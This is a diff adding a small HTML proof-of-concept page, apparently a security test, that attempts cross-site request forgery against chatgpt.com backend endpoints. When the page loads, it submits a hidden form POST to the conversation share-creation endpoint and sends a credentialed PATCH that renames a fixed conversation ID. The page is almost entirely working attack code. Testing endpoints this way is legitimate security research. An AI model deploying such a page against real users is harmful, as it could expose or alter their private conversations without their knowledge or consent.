@@ -1,0 +1,75 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover" />
+    <meta name="color-scheme" content="light dark" />
+    <link rel="icon" href="data:," />
+    <title>CSRF Test Page</title>
+    <style>
+      * { box-sizing: border-box; }
+      body {
+        margin: 0;
+        padding: 24px;
+        padding-bottom: max(env(safe-area-inset-bottom, 0px), var(--bottom-padding, 0px));
+        font-family: monospace;
+        font-size: 22px;
+        line-height: 1.6;
+        overflow-wrap: anywhere;
+      }
+      p { margin: 0 0 16px; }
+    </style>
+  </head>
+  <body>
+    <p>Conversation ID: 6b187c26-d580-83ec-8ddc-d89e4f28d17a</p>
+    <p id="share-line">SHARE: not run yet</p>
+    <p id="patch-line">PATCH: not run yet</p>
+
+    <iframe name="csrf-sink" style="display:none" title="" aria-hidden="true"></iframe>
+    <form id="share-form" method="POST" action="https://chatgpt.com/backend-api/share/create" target="csrf-sink" style="display:none">
+      <input type="hidden" name="conversation_id" value="6b187c26-d580-83ec-8ddc-d89e4f28d17a" />
+    </form>
+
+    <script>
+      (function () {
+        var CONV_ID = '6b187c26-d580-83ec-8ddc-d89e4f28d17a';
+        var shareLine = document.getElementById('share-line');
+        var patchLine = document.getElementById('patch-line');
+        var ran = false;
+
+        function run() {
+          if (ran) return;
+          ran = true;
+
+          // (1) Hidden form POST to /share/create, into the hidden iframe.
+          var ts = new Date().toISOString();
+          try {
+            document.getElementById('share-form').submit();
+            shareLine.textContent = 'SHARE: form POST submitted at ' + ts + ' (response not readable cross-origin)';
+          } catch (e) {
+            shareLine.textContent = 'SHARE: form submit failed at ' + ts + ' — ' + e.message;
+          }
+
+          // (2) PATCH rename attempt with credentials included.
+          patchLine.textContent = 'PATCH: running…';
+          fetch('https://chatgpt.com/backend-api/conversation/' + CONV_ID, {
+            method: 'PATCH',
+            credentials: 'include',
+            headers: { 'Content-Type': 'text/plain' },
+            body: JSON.stringify({ title: 'CSRF-TEST-RENAME' })
+          }).then(function (r) {
+            patchLine.textContent = 'PATCH: fetch resolved, status = ' + r.status + ', type = ' + r.type;
+          }).catch(function (err) {
+            patchLine.textContent = 'PATCH: fetch error — ' + err.message;
+          });
+        }
+
+        if (document.readyState === 'complete') {
+          run();
+        } else {
+          window.addEventListener('load', run);
+        }
+      })();
+    </script>
+  </body>
+</html>
